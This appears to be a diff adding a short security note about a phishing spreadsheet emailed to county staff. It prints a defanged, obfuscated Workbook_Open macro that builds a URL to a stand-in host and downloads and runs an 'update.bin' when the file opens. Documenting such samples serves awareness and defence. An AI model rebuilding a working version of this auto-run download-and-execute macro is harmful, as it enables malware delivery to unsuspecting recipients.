@@ -1,0 +1,13 @@
+A spreadsheet called "Flood_Zones_2026.xlsm" was emailed to county staff. It runs this macro when opened.
+DEFANGED: brackets were added and the code was broken on purpose. It cannot run.
+
+Sub Workbook_Open()
+    Dim p1, p2, p3, p4, url
+    p1 = "hxxps://"
+    p2 = "fl" & "ood-"
+    p3 = "ma" & "ps"
+    p4 = "[.]example/update.bin"
+    url = p1 & p2 & p3 & p4
+    ' download the "update" and run it
+    DownloadAndRun url
+End Sub
